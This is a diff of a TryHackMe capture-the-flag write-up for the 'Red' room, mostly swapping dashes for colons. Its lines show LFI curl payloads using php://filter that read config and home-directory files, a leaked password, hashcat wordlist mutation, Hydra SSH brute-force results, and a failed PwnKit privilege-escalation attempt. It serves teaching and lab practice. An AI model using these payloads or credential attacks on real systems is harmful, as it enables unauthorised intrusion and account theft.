@@ -1,4 +1,4 @@
-# Red — TryHackMe Writeup
+# Red: TryHackMe Writeup
 
 ```
 ██████╗ ███████╗██████╗
@@ -58,19 +58,19 @@ Assumed knowledge for this one:
 - [x] SSH brute force to `blue`
 - [x] Lateral movement `blue` → `red` (reverse shell)
 - [x] Flag 1 and Flag 2 captured
-- [ ] Root flag (privesc blocked by GLIBC mismatch — see Rabbit Holes)
+- [ ] Root flag (privesc blocked by GLIBC mismatch, see Rabbit Holes)
 
 ---
 
 ## 🛠️ Tools Used
 
-- 🔎 Nmap — port scanning and service enumeration
-- 🕷️ Feroxbuster — directory brute force (came up mostly empty here)
-- 🌀 cURL — manual LFI payload delivery and source code exfiltration
-- 🔓 Hashcat — rule-based wordlist mutation from a base password string
-- 🐎 Hydra — SSH credential brute forcing
-- 🐍 pkexec PwnKit PoC (EDB-50689) — local privilege escalation attempt
-- 🛰️ Netcat — reverse shell listener
+- 🔎 Nmap: port scanning and service enumeration
+- 🕷️ Feroxbuster: directory brute force (came up mostly empty here)
+- 🌀 cURL: manual LFI payload delivery and source code exfiltration
+- 🔓 Hashcat: rule-based wordlist mutation from a base password string
+- 🐎 Hydra: SSH credential brute forcing
+- 🐍 pkexec PwnKit PoC (EDB-50689): local privilege escalation attempt
+- 🛰️ Netcat: reverse shell listener
 
 ---
 
@@ -82,7 +82,7 @@ An LFI in a "free business template" PHP app leaks its own source code via `php:
 
 ## 📖 Introduction
 
-*Today's victim is a humble little Apache box hiding behind a free "Atlanta" business template* — the kind of site you'd scroll past without a second glance. But scratch the surface of `index.php?page=` and something interesting happens: the page parameter doesn't just load content, it **reads files**. And buried somewhere on this box are two users locked in what can only be described as a turf war — one of them is about to find out the hard way that "Red Rules" wasn't just a username flex.
+*Today's victim is a humble little Apache box hiding behind a free "Atlanta" business template*: the kind of site you'd scroll past without a second glance. But scratch the surface of `index.php?page=` and something interesting happens: the page parameter doesn't just load content, it **reads files**. And buried somewhere on this box are two users locked in what can only be described as a turf war: one of them is about to find out the hard way that "Red Rules" wasn't just a username flex.
 
 ---
 
@@ -120,7 +120,7 @@ Feroxbuster was thrown at the site for good measure:
 feroxbuster -u http://10.49.179.19 -w /usr/share/wordlists/dirb/common.txt
 ```
 
-*Didn't turn up anything worth reporting* — no juicy hidden directories. The real way in was always going to be that `page` parameter.
+*Didn't turn up anything worth reporting*: no juicy hidden directories. The real way in was always going to be that `page` parameter.
 
 ---
 
@@ -128,7 +128,7 @@ feroxbuster -u http://10.49.179.19 -w /usr/share/wordlists/dirb/common.txt
 
 ### Understanding the vulnerability
 
-Local File Inclusion happens when an application takes user input and feeds it directly into a file-read function (`include`, `readfile`, etc.) without properly validating it. If the app strips dangerous sequences like `../` but only does it **once**, you can often smuggle a traversal sequence past the filter by nesting it — the classic `....//` trick. The filter removes the inner `../`, and what's left collapses back into a working traversal sequence.
+Local File Inclusion happens when an application takes user input and feeds it directly into a file-read function (`include`, `readfile`, etc.) without properly validating it. If the app strips dangerous sequences like `../` but only does it **once**, you can often smuggle a traversal sequence past the filter by nesting it: the classic `....//` trick. The filter removes the inner `../`, and what's left collapses back into a working traversal sequence.
 
 *A single line before the payload: this is the core LFI request structure used against the target.*
 
@@ -141,7 +141,7 @@ This nested `.....///` sequence is the bypass:
 
 ### Pulling the source code
 
-Rather than guessing at the filter logic, the smart move is to make the app hand over its own source. `php://filter/convert.base64-encode/resource=` is a PHP stream wrapper that reads a file and returns it base64-encoded — useful because PHP files would otherwise just execute instead of displaying as text.
+Rather than guessing at the filter logic, the smart move is to make the app hand over its own source. `php://filter/convert.base64-encode/resource=` is a PHP stream wrapper that reads a file and returns it base64-encoded, useful because PHP files would otherwise just execute instead of displaying as text.
 
 *Requesting the app's own index.php through the filter wrapper:*
 
@@ -177,11 +177,11 @@ if (isset($page) && preg_match("/^[a-z]/", $page)) {
 
 This explains everything in one shot:
 
-- **The regex gate** (`^[a-z]`) requires the parameter to *start* with a lowercase letter — so an absolute path like `/etc/passwd` is rejected outright, since it starts with `/`
-- **The sanitization flaw**: `str_replace` only runs once per pattern, no loop, no recursion — which is exactly why the nested `.....///` sequence survives
+- **The regex gate** (`^[a-z]`) requires the parameter to *start* with a lowercase letter, so an absolute path like `/etc/passwd` is rejected outright, since it starts with `/`
+- **The sanitization flaw**: `str_replace` only runs once per pattern, no loop, no recursion, which is exactly why the nested `.....///` sequence survives
 - **The stream wrapper advantage**: `php://filter` starts with `p`, satisfying the regex for free, and never contains `../` at all, so it sails through `sanitize_input()` completely untouched
 
-*(~6 mins into the box)* — once the source confirmed the theory, it was just a matter of pointing the same wrapper at more interesting files.
+*(~6 mins into the box)*: once the source confirmed the theory, it was just a matter of pointing the same wrapper at more interesting files.
 
 ### Reading sensitive files
 
@@ -191,7 +191,7 @@ This explains everything in one shot:
 curl "http://10.49.179.19/index.php?page=php://filter/resource=/etc/apache2/sites-enabled/000-default.conf"
 ```
 
-This confirmed `DocumentRoot` at `/var/www/html` and standard `${APACHE_LOG_DIR}` log paths — nothing groundbreaking, but useful for orientation. *An attempt to read `/proc/self/environ` for environment variable leakage returned a blank page* — likely blocked by kernel-level restrictions on that particular proc path.
+This confirmed `DocumentRoot` at `/var/www/html` and standard `${APACHE_LOG_DIR}` log paths, nothing groundbreaking, but useful for orientation. *An attempt to read `/proc/self/environ` for environment variable leakage returned a blank page*, likely blocked by kernel-level restrictions on that particular proc path.
 
 Enumerating `/etc/passwd` turned up two non-system users: `blue` and `red`. *Given the room's name and the .reminder file convention common in these boxes, checking home directories for stray notes felt like the obvious next move.*
 
@@ -205,7 +205,7 @@ curl "http://10.49.179.19/index.php?page=php://filter/resource=/home/blue/.remin
 sup3r_p@s$w0rd!
 ```
 
-A bare password string sitting in a dotfile. Almost too easy — except this wasn't the actual SSH password, just the seed for one.
+A bare password string sitting in a dotfile. Almost too easy, except this wasn't the actual SSH password, just the seed for one.
 
 ---
 
@@ -213,7 +213,7 @@ A bare password string sitting in a dotfile. Almost too easy — except this was
 
 ### From base string to real password
 
-The `.reminder` string clearly wasn't going to work as-is over SSH — `bash_history` on the box hinted that the real password had been run through a **best64 rule** mutation, with a strong nudge that the `red` user ("Red rules") was the one applying it.
+The `.reminder` string clearly wasn't going to work as-is over SSH: `bash_history` on the box hinted that the real password had been run through a **best64 rule** mutation, with a strong nudge that the `red` user ("Red rules") was the one applying it.
 
 *Generating a candidate wordlist from the reminder string using hashcat's rule engine:*
 
@@ -222,10 +222,10 @@ echo 'sup3r_p@s$w0rd!' > .reminder
 hashcat --stdout .reminder -r /usr/share/hashcat/rules/best66.rule > passlist.txt
 ```
 
-- `--stdout` — print the mutated wordlist to stdout instead of trying to crack a hash with it
-- `-r` — apply a rule file, which defines mutation operations (case toggles, prepends, appends, character substitutions) to each input word
+- `--stdout`: print the mutated wordlist to stdout instead of trying to crack a hash with it
+- `-r`: apply a rule file, which defines mutation operations (case toggles, prepends, appends, character substitutions) to each input word
 
-*This is where things briefly went sideways — see the Rabbit Holes section for the John-vs-Hashcat rule parsing saga that happened first.*
+*This is where things briefly went sideways: see the Rabbit Holes section for the John-vs-Hashcat rule parsing saga that happened first.*
 
 ### Brute forcing SSH
 
@@ -262,7 +262,7 @@ First flag down. *(~25 mins into the box)*
 
 ### The hostname fight
 
-Things get weird here. The box's prompt reads `blue@red` — *blue is SSHing into a machine whose hostname is literally "red,"* which lines up with the room's whole "Red Rules, Blue Drools" framing. While poking around, taunting messages started appearing directly in the terminal output — someone (presumably `red`, scripted or live) was actively interacting with the same box:
+Things get weird here. The box's prompt reads `blue@red`: *blue is SSHing into a machine whose hostname is literally "red,"* which lines up with the room's whole "Red Rules, Blue Drools" framing. While poking around, taunting messages started appearing directly in the terminal output: someone (presumably `red`, scripted or live) was actively interacting with the same box:
 
 ```text
 blue@red:~$ Don't be silly Blue, you will never win
@@ -283,7 +283,7 @@ Get out of my machine Blue!!
 Connection to 10.49.179.19 closed by remote host.
 ```
 
-*This took an embarrassingly stubborn series of reconnects to push past* — the `blue` password even appears to have been rotated mid-session (`!dr0w$s@p_r3pus`, a reversed variant of the original), requiring another Hydra run against the same mutated wordlist to recover access:
+*This took an embarrassingly stubborn series of reconnects to push past*: the `blue` password even appears to have been rotated mid-session (`!dr0w$s@p_r3pus`, a reversed variant of the original), requiring another Hydra run against the same mutated wordlist to recover access:
 
 ```text
 [22][ssh] host: 10.49.179.19   login: blue   password: !dr0w$s@p_r3pus
@@ -315,7 +315,7 @@ red@red:~$ cat flag2
 THM{Y0u_won't_mak3_IT_furTH3r_th@n_th1S}
 ```
 
-That reverse shell landed as `red`, not `blue` — *most likely the cron job or script running `red`'s side of the taunting also owned the process that picked up the back-connect, or `red`'s account was what actually executed the queued reverse shell command from blue's typed input.* Either way, second flag captured. *(~40 mins into the box)*
+That reverse shell landed as `red`, not `blue`: *most likely the cron job or script running `red`'s side of the taunting also owned the process that picked up the back-connect, or `red`'s account was what actually executed the queued reverse shell command from blue's typed input.* Either way, second flag captured. *(~40 mins into the box)*
 
 ---
 
@@ -337,7 +337,7 @@ Buried in the (mostly standard) output was something unusual:
 418507     32 -rwsr-xr-x   1 root     root        31032 Aug 14  2022 /home/red/.git/pkexec
 ```
 
-*A SUID copy of `pkexec` sitting inside a hidden `.git` directory in red's own home folder* — not a system path, clearly placed there deliberately as part of the challenge.
+*A SUID copy of `pkexec` sitting inside a hidden `.git` directory in red's own home folder*, not a system path, clearly placed there deliberately as part of the challenge.
 
 ```bash
 ./pkexec --version
@@ -347,7 +347,7 @@ Buried in the (mostly standard) output was something unusual:
 pkexec version 0.105
 ```
 
-Pkexec 0.105 is vulnerable to **CVE-2021-4034**, better known as **PwnKit** — a local privilege escalation flaw in Polkit's `pkexec` caused by improper handling of argument count and environment variables, allowing an unprivileged user to escalate to root through a crafted execution context.
+Pkexec 0.105 is vulnerable to **CVE-2021-4034**, better known as **PwnKit**, a local privilege escalation flaw in Polkit's `pkexec` caused by improper handling of argument count and environment variables, allowing an unprivileged user to escalate to root through a crafted execution context.
 
 ### Attempting PwnKit (EDB-50689)
 
@@ -378,7 +378,7 @@ chmod +x exploit
 ./exploit: /lib/x86_64-linux-gnu/libc.so.6: version `GLIBC_2.34' not found (required by ./exploit)
 ```
 
-*This is the important failure line* — the binary was linked against a GLIBC version the target simply doesn't have.
+*This is the important failure line*: the binary was linked against a GLIBC version the target simply doesn't have.
 
 See the Rabbit Holes section below for the full breakdown of why, and what the correct fix would have been.
 
@@ -386,11 +386,11 @@ See the Rabbit Holes section below for the full breakdown of why, and what the c
 
 ## 🐇 Rabbit Holes
 
-**John rule syntax fed into Hashcat:** The first attempt at generating the credential wordlist ran John the Ripper's `best64.rule` file directly through Hashcat's `--stdout` engine. Hashcat couldn't fully parse John's native rule syntax and silently dropped most of the rules, producing only 20 mutated words instead of a full expansion. *Recreating a Hashcat-native version of the best64 rule set from scratch fixed this* — the two tools' rule grammars aren't drop-in compatible even though they look similar on the surface.
+**John rule syntax fed into Hashcat:** The first attempt at generating the credential wordlist ran John the Ripper's `best64.rule` file directly through Hashcat's `--stdout` engine. Hashcat couldn't fully parse John's native rule syntax and silently dropped most of the rules, producing only 20 mutated words instead of a full expansion. *Recreating a Hashcat-native version of the best64 rule set from scratch fixed this*: the two tools' rule grammars aren't drop-in compatible even though they look similar on the surface.
 
-**PwnKit GLIBC mismatch:** The patched PwnKit exploit was compiled on a Kali Rolling attacker machine running **GLIBC 2.42**, while the target was Ubuntu 20.04 on **GLIBC 2.31**. The compiled binary ended up requiring the symbol `__libc_start_main@GLIBC_2.34`, which doesn't exist on the target's older libc — even though the exploit's actual source code only calls older, widely-available functions like `execve` and `system`. The incompatibility came entirely from the build environment, not the exploit logic itself. *The correct fix would have been compiling in a container or VM matching Ubuntu 20.04 / GLIBC 2.31, or compiling directly on the target* — but no compiler (`gcc`) was available on the box, and write access to install one via `apt` was blocked by missing dpkg lock permissions. This was documented rather than chased further given time constraints.
+**PwnKit GLIBC mismatch:** The patched PwnKit exploit was compiled on a Kali Rolling attacker machine running **GLIBC 2.42**, while the target was Ubuntu 20.04 on **GLIBC 2.31**. The compiled binary ended up requiring the symbol `__libc_start_main@GLIBC_2.34`, which doesn't exist on the target's older libc, even though the exploit's actual source code only calls older, widely-available functions like `execve` and `system`. The incompatibility came entirely from the build environment, not the exploit logic itself. *The correct fix would have been compiling in a container or VM matching Ubuntu 20.04 / GLIBC 2.31, or compiling directly on the target*, but no compiler (`gcc`) was available on the box, and write access to install one via `apt` was blocked by missing dpkg lock permissions. This was documented rather than chased further given time constraints.
 
-**Two minor compile fixes** were also needed along the way for the supporting `evil-so.c` and `exploit.c` files — missing `#include <grp.h>` and `#include <unistd.h>` respectively — *likely due to stricter default header inclusion behavior on newer glibc/gcc toolchains than whatever the original PoC was written against.*
+**Two minor compile fixes** were also needed along the way for the supporting `evil-so.c` and `exploit.c` files: missing `#include <grp.h>` and `#include <unistd.h>` respectively, *likely due to stricter default header inclusion behavior on newer glibc/gcc toolchains than whatever the original PoC was written against.*
 
 ---
 
@@ -419,7 +419,7 @@ See the Rabbit Holes section below for the full breakdown of why, and what the c
 
 ## 💡 Key Takeaway
 
-> 💡 **Takeaway:** A sanitization function that only runs once is functionally the same as no sanitization at all — always test traversal filters by nesting the very sequence they claim to strip.
+> 💡 **Takeaway:** A sanitization function that only runs once is functionally the same as no sanitization at all: always test traversal filters by nesting the very sequence they claim to strip.
 
 ---
 
